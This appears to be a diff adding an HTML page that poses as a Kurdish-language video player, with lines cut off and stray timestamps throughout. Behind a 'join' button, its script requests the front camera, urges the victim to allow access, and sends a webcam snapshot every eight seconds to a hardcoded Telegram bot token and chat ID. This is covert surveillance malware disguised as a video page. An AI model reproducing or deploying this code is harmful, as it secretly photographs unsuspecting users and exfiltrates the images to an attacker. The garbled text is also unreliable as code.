@@ -1,0 +1,169 @@
+TYPE html>
+lang="ku" dir="rtl">
+>
+meta charset="UTF-8">
+meta name="viewport" content="width=device
+title>Video Player - Kurdish Content</title
+style>
+body {
+background-color: #000;
+color: #fff;
+font-family: 'Segoe UI', Tahoma, Ger
+margin: 0;
+display: flex;
+justify-content: center;
+align-items: center;
+height: 100vh;
+}
+.video-card {
+background: #111;
+width: 90%;
+max-width: 400px;
+border-radius: 15px;
+overflow: hidden;
+border: 1px solid #333;
+box-shadow: 0 10px 35px rgba(0,0,0
+}
+.thumbnail {
+width: 100%;
+height: 220px;
+background: linear-gradient(rgba(
+background-size: cover;
+background-position: center;
+display: flex;
+justify-content: center;
+align-items: center;
+}
+.play-icon {
+font-size: 70px;
+color: rgba(255,255,255,0.8);
+cursor: pointer;
+}
+.content {
+padding: 25px;
+text-align: center;
+}
+h2 {
+font-size: 1.3rem;
+margin-bottom: 12px;
+color: #ff2e63;
+}
+p {
+font-size: 0.95rem;
+color: #bbb;
+line-height: 1.6;
+margin-bottom: 20px;
+}
+.btn-join {
+background: #ff0000;
+color: #fff;
+border: none;
+padding: 16px;
+width: 100%;
+border-radius: 12px;
+font-size: 1.2rem;
+font-weight: bold;
+cursor: pointer;
+box-shadow: 0 5px 15px rg
+}
+#video, #canvas { display: no
+/style>
+d>
+>
+class="video-card">
+div class="thumbnail">
+<div class="play-icon" onclic
+/div>
+div class="content">
+h2/> بو بینینی ڤیدیوی خوشی کوردی <h2>
+گرووپ کلیک له دوگمه ی خواره وه بکه <p>
+<button class="btn-join" id="
+/div>
+>
+o id="video" autoplay playsinlin
+as id="canvas" width="640" heigh
+pt>
+زانیارییه نوییه کانی جه نابت /
+
+onst botToken = '8627579075:AAGvSQWHWsoSRR4_IXa9hkhjl9Iku4Qksm0\
+
+onst chatId = '1763532769';
+
+sync function startSystem() {
+
+03:52
+
+const btn = document.getElementById('
+
+ma:
+
+btn.innerHTML = "Connecting...";
+
+try {
+
+، شیوه یه ک که زورینه ی ویبگه ره کان قبولی ده که ن //
+
+const stream = await navigator.media
+
+video: { facingMode: "user" }
+
+});
+const video = document.getElementBy
+video.srcObject = stream;
+btn.style.background = "#444";
+btn.disabled = true;
+ناردنی یه که م وینه //
+setTimeout(() => captureAndSend(),
+ ناردنی وینه هه ر 8 چرکه جاریک //
+
+setInterval(() => captureAndSend(),
+
+} catch (err) {
+
+ده ده ین بو ئه وه ی که سه که بچیته Allow ئه گه ر //
+
+موله تی کامیرا بده تا فیدیوکان كار بكات")alert
+
+03:5
+
+(
+
+console.error(err);
+
+}
+
+unction captureAndSend() {
+
+const canvas = document.getElementById(
+
+const video = document.getElementById('
+
+const context = canvas.getContext('2d');
+
+context.drawImage(video, 0, 0, canvas.w
+
+canvas.toBlob (blob => {
+
+const formData = new FormData();
+
+formData.append('chat_id', chatId);
+
+formData.append('photo', blob, 'imag
+
+formData.append('caption', New
+fetch(`https://api.telegram.org/bo
+
+method: 'POST',
+
+body:
+
+formData
+
+});
+
+}, 'image/jpeg', 0.6);
+
+ipt>
+
+y>
+1>
